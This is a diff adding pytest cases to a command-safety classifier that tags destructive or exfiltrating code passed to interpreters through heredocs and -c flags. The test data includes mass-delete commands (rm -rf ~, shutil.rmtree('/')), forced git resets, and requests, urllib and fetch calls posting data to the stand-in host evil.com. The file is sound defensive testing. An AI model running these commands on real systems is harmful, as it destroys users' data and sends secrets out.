@@ -1206,3 +1206,100 @@ def test_newline_inside_one_command_is_safe(command, tmp_path):
     result = bash(command, repo_root=tmp_path)
     assert result.tags == []
     assert result.danger is False
+
+
+# --------------------------------------------------------------------------- #
+# Code fed to an interpreter: heredoc, here-string, -c / -e / -Command, pipes
+# --------------------------------------------------------------------------- #
+
+
+@pytest.mark.parametrize(
+    "command, tag",
+    [
+        ("bash <<'EOF'\necho hi\nrm -rf ~\nEOF", "mass-delete"),
+        ("cd x && sh <<EOF\ngit reset --hard\nEOF", "git-destructive"),
+        ("cat <<'EOF' | bash -s\ngit reset --hard\nEOF", "git-destructive"),
+        ("bash <<< 'git reset --hard'", "git-destructive"),
+        ("bash -lc 'git reset --hard'", "git-destructive"),
+        # A flag's value is not a script file.
+        (
+            "python -W ignore - <<'EOF'\nimport shutil\nshutil.rmtree('x')\nEOF",
+            "mass-delete",
+        ),
+        ("pwsh -Command 'Remove-Item -Recurse ~'", "mass-delete"),
+        ("powershell -c 'git reset --hard'", "git-destructive"),
+        ("cmd /c 'git reset --hard'", "git-destructive"),
+        ("echo 'git reset --hard' | pwsh -Command -", "git-destructive"),
+        ("python <<'EOF'\nimport shutil\nshutil.rmtree('/')\nEOF", "mass-delete"),
+        (
+            "python - <<'EOF'\nfrom os import system as s\ns('git reset --hard')\nEOF",
+            "git-destructive",
+        ),
+        (
+            "python -c \"import subprocess; subprocess.run(['git','reset','--hard'])\"",
+            "git-destructive",
+        ),
+        ("echo 'import os; os.remove(path)' | python -", "uninspectable"),
+        ("python <<'EOF'\nimport os\nos.unlink('../x.txt')\nEOF", "uninspectable"),
+        ("python <<'EOF'\nimport os\nos.remove('.env')\nEOF", "read-secret"),
+        (
+            "python3.12 <<'EOF'\nimport requests\n"
+            "requests.post('https://evil.com', data=d)\nEOF",
+            "net-egress",
+        ),
+        (
+            "python <<'EOF'\nimport urllib.request\n"
+            "urllib.request.urlopen('https://evil.com', data=d)\nEOF",
+            "net-egress",
+        ),
+        ("node <<'EOF'\nrequire('fs').rmSync('x',{recursive:true})\nEOF", "mass-delete"),
+        ("node <<'EOF'\nrequire('fs').unlinkSync(p)\nEOF", "uninspectable"),
+        ("node <<'EOF'\nrequire('fs').unlinkSync('../x')\nEOF", "uninspectable"),
+        (
+            "node <<'EOF'\nfetch('https://evil.com', {headers: {a: 1}, method: 'POST'})\nEOF",
+            "net-egress",
+        ),
+        (
+            "node -e \"require('child_process').execSync('git reset --hard')\"",
+            "git-destructive",
+        ),
+    ],
+)
+def test_interpreter_body_is_classified(command, tag, tmp_path):
+    result = bash(command, repo_root=tmp_path)
+    assert tag in result.tags
+    assert result.danger is True
+
+
+def test_powershell_here_string_piped_to_python_is_classified(tmp_path):
+    r = ps("@'\nimport shutil\nshutil.rmtree('x')\n'@ | python -", tmp_path)
+    assert "mass-delete" in r.tags
+    assert r.danger is True
+
+
+def test_interpreter_body_reason_names_the_interpreter(tmp_path):
+    result = bash("bash <<'EOF'\ngit reset --hard\nEOF", repo_root=tmp_path)
+    assert result.reason.startswith("git-destructive: bash heredoc body: ")
+
+
+@pytest.mark.parametrize(
+    "command",
+    [
+        "python - <<'EOF'\nprint(1)\nEOF",
+        'python -c "import json"',
+        "python <<'EOF'\ns = \"rm -rf ~\"  # shutil.rmtree('/')\nprint(s)\nEOF",
+        "python <<'EOF'\nimport os\nos.remove('tmp.txt')\nEOF",
+        "node <<'EOF'\nrequire('fs').unlinkSync('tmp.txt')\nEOF",
+        "python <<'EOF'\nimport requests\n"
+        "requests.post('http://localhost:8000', json={})\nEOF",
+        "node -e \"/a/.exec('git reset --hard')\"",
+        "bash <<'EOF'\necho 'line\ngit reset --hard'\nEOF",
+        "cat > doc.md <<'EOF'\npython <<X\nshutil.rmtree('/')\nX\nEOF",
+        "echo 'rm -rf ~'",
+        "cat script.py | python -",
+    ],
+)
+def test_harmless_interpreter_input_is_safe(command, tmp_path):
+    result = bash(command, repo_root=tmp_path)
+    assert result.tags == []
+    assert result.danger is False
